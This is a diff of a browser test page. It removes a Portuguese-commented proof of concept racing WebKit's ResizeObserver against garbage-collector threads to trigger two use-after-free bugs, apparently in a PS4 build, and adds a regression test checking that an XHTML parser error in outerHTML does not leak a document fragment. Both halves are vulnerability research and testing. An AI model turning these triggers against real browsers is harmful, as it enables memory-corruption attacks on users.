@@ -1,200 +1,71 @@
-<!DOCTYPE html>
+<!doctype html>
+<meta charset="utf-8">
 <body>
-<button onclick="run(1)">Finding 1 — m_activeObservationTargets</button>
-<button onclick="run(2)">Finding 2 — m_observations</button>
-<pre id="log"></pre>
+<p>This tests encountering a XML parser error during outerHTML. WebKit should not expose the shared document fragment.</p>
+<div id="result"></div>
+<script src="resources/gc.js"></script>
 <script>
-// gc() padrao do WebKit:
-// Satura o eden space → JSC inicia marking paralelo em helper threads.
-// NAO chama Heap::collectNow(); retorna imediatamente.
-// O GC corre em background enquanto o main thread continua nos callbacks.
-function gc() {
-    function gcRec(n) {
-        if (n < 1) return {};
-        var temp = { i: "ab" + i + (i / 100000) };
-        temp += "foo";
-        gcRec(n - 1);
+(() => {
+
+
+    let walker;
+    window.parentDonor = document.createElement("input");
+    parentDonor.type = "radio";
+    parentDonor.name = "g";
+
+    window.childReady = () => {
+        const escaped = window.parentDonor;
+        if (!escaped || escaped.parentNode) {
+            result.textContent = 'FAIL - escaped did not have a parent';
+            return;
+        }
+
+        document.adoptNode(escaped);
+        walker = document.createTreeWalker(escaped);
+        window.parentDonor = null;
+
+        document.querySelector("iframe").remove();
+
+        setTimeout(() => {
+            gc();
+
+            const nodeType = walker.currentNode.getRootNode({ composed: true }).nodeType;
+            result.textContent = nodeType == Node.ELEMENT_NODE ? 'PASS' : `FAIL - bad node type: ${nodeType}`;
+    
+        }, 0);
+    };
+
+    const childSource = `<?xml version="1.0"?>
+<html xmlns="http://www.w3.org/1999/xhtml">
+<body>
+<div id="victim"></div>
+<div id="cleanup"></div>
+<script><![CDATA[
+(() => {
+    class XFragmentEscape extends HTMLElement {
+        constructor() {
+            super();
+            this.after(parent.parentDonor);
+        }
     }
-    for (var i = 0; i < 10000; i++) gcRec(10);
-}
+    customElements.define("x-fragment-escape", XFragmentEscape);
 
-const L = document.getElementById('log');
-function log(msg) { L.textContent += msg + '\n'; }
-function raf()    { return new Promise(r => requestAnimationFrame(() => setTimeout(r, 0))); }
-function wait(ms) { return new Promise(r => setTimeout(r, ms)); }
-
-const BATCHES = 15;
-
-// =============================================================================
-// FINDING 1 — TOCTOU em m_activeObservationTargets
-//
-// Trecho vulnerável (ps4/ResizeObserver.cpp linhas 192-194):
-//   for (auto& target : m_activeObservationTargets) {   <- GC helper thread le
-//       if (containsWebCoreOpaqueRoot(visitor, target.get()))
-//           return true;
-//   }
-//
-// Concorre com deliverObservations() (linha 161):
-//   auto local = std::exchange(m_activeObservationTargets, {});
-//   jsCallback->handleEvent(...);   <- callbacks rodam aqui
-//   // fim do escopo -> local destruido -> storage antigo liberado
-//
-// Estrategia:
-//   No PRIMEIRO callback gc() satura o eden → helper threads acordam e
-//   percorrem opaque roots lendo m_activeObservationTargets.
-//   Os N-1 callbacks restantes esticam a janela de risco.
-//   Quando deliverObservations sai do escopo, o storage antigo e destruido
-//   enquanto os helper threads ainda podem estar lendo → UAF.
-// =============================================================================
-async function finding1() {
-    const N = 80;
-    let total = 0;
-
-    for (let b = 0; b < BATCHES; b++) {
-        const els = [], obs = [];
-        let fired = 0, gcFired = false;
-
-        // Elementos com dimensoes reais: ResizeObserver so dispara com layout concreto.
-        // left:-9999px mantem fora da tela sem CSS extra.
-        for (let i = 0; i < N; i++) {
-            const el = document.createElement('div');
-            el.style.cssText = `width:${40+i}px;height:40px;position:absolute;left:-9999px;top:${i*42}px`;
-            document.body.appendChild(el);
-            els.push(el);
-        }
-        await raf(); // layout pass
-
-        for (let i = 0; i < N; i++) {
-            const o = new ResizeObserver(() => {
-                fired++;
-                if (!gcFired) {
-                    gcFired = true;
-                    // Dentro de deliverObservations().
-                    // std::exchange ja rodou; storage antigo esta na var local.
-                    // gc() → helper threads acordam → leem m_activeObservationTargets.
-                    // Os N-1 callbacks restantes rodam no main thread enquanto
-                    // os helper threads leem o storage que sera destruido ao
-                    // sair do escopo de deliverObservations. Janela de UAF.
-                    gc();
-                }
-            });
-            o.observe(els[i]);
-            obs.push(o);
-        }
-
-        await raf();
-        // Mudar todas as N larguras de uma vez:
-        // gatherObservations() preenche m_activeObservationTargets com N Ref<Element>.
-        // deliverObservations() chama std::exchange + N callbacks em sequencia.
-        els.forEach((el, i) => { el.style.width = (50 + i % 10) + 'px'; });
-        await raf();
-        await raf();
-
-        total += fired;
-        els.forEach(el => el.remove());
-        obs.forEach(o => o.disconnect());
-        log('F1 batch ' + (b+1) + '/' + BATCHES + ' callbacks=' + fired);
-        await wait(60);
-    }
-    log('Finding 1 concluido — total callbacks=' + total);
-}
-
-// =============================================================================
-// FINDING 2 — Iterator invalidation em m_observations
-//
-// Trecho vulneravel (ps4/ResizeObserver.cpp linhas 188-191):
-//   for (auto& observation : m_observations) {          <- GC helper thread le
-//       if (auto* target = observation->target(); target &&
-//           containsWebCoreOpaqueRoot(visitor, target))
-//           return true;
-//   }
-//
-// Concorre com unobserve() → removeObservation():
-//   m_observations.removeFirstMatching(...)  <- desloca elementos no vetor
-//
-// E com observe() → observeInternal():
-//   m_observations.append(...)               <- possivel realloc do buffer
-//
-// Se GC helper esta no indice i e removeFirstMatching desloca elementos:
-//   o indice aponta para entrada diferente → observation skipada →
-//   opaque root nao encontrado → wrapper JS coletado prematuramente → UAF.
-//
-// Detectado via FinalizationRegistry:
-//   Se um observer ainda referenciado em obs[] for coletado → prematureGC=true.
-// =============================================================================
-async function finding2() {
-    const N = 100;
-    let totalCb = 0, totalUn = 0, prematureGC = false;
-
-    const reg = typeof FinalizationRegistry !== 'undefined'
-        ? new FinalizationRegistry(id => {
-            prematureGC = true;
-            log('COLETA PREMATURA: ' + id);
-          })
-        : null;
-
-    for (let b = 0; b < BATCHES; b++) {
-        const els = [], obs = [];
-        let fired = 0, gcFired = false;
-
-        for (let i = 0; i < N; i++) {
-            const el = document.createElement('div');
-            el.style.cssText = `width:40px;height:40px;position:absolute;left:-9999px;top:${i*42}px`;
-            document.body.appendChild(el);
-            els.push(el);
-        }
-        await raf();
-
-        for (let i = 0; i < N; i++) {
-            const target = els[i];
-            const o = new ResizeObserver((_, self) => {
-                fired++;
-                if (!gcFired) {
-                    gcFired = true;
-                    // gc() → helper threads iniciam marcacao de opaque roots.
-                    // A partir daqui, helper threads tentam iterar m_observations
-                    // enquanto TODOS os N callbacks abaixo chamam unobserve+observe.
-                    gc();
-                }
-                // removeFirstMatching → desloca m_observations[j..N-1]
-                // append              → possivel realloc do buffer
-                // Ambos correm com GC helper thread lendo o vetor.
-                self.unobserve(target);
-                self.observe(target);
-                totalUn++;
-            });
-            if (reg) reg.register(o, 'o-b' + b + '-' + i);
-            o.observe(target);
-            obs.push(o);
-        }
-
-        await raf();
-        els.forEach((el, i) => { el.style.width = (50 + i % 10) + 'px'; });
-        await raf();
-        await raf();
-
-        totalCb += fired;
-        // Manter obs[] vivo ate aqui: FinalizationRegistry detecta
-        // coleta enquanto ainda referenciado.
-        els.forEach(el => el.remove());
-        obs.forEach(o => o.disconnect());
-        obs.length = 0; // libera referencias → GC pode coletar agora
-        gc();           // coleta final → dispara registry se aplicavel
-        log('F2 batch ' + (b+1) + '/' + BATCHES + ' callbacks=' + fired + ' unobserves=' + totalUn);
-        await wait(80);
+    try {
+        document.getElementById("victim").outerHTML =
+            "<x-fragment-escape></x-fragment-escape><";
+    } catch (error) {
     }
 
-    await raf();
-    gc();
-    await wait(200);
-    log('Finding 2 concluido — ' + (prematureGC ? 'COLETA PREMATURA DETECTADA' : 'estavel'));
-    log('total callbacks=' + totalCb + ' unobserves=' + totalUn);
-}
-
-async function run(f) {
-    log('\n=== Finding ' + f + ' iniciado ===');
-    if (f === 1) await finding1();
-    else         await finding2();
-}
-</script>
+    document.getElementById("cleanup").innerHTML =
+        '<span xmlns="http://www.w3.org/1999/xhtml">cleanup</span>';
+    parent.childReady();
+})();
+]]><\/script>
 </body>
+</html>`;
+
+    const frame = document.createElement("iframe");
+    frame.src = URL.createObjectURL(new Blob([childSource], { type: "application/xhtml+xml" }));
+    document.body.append(frame);
+})();
+</script>
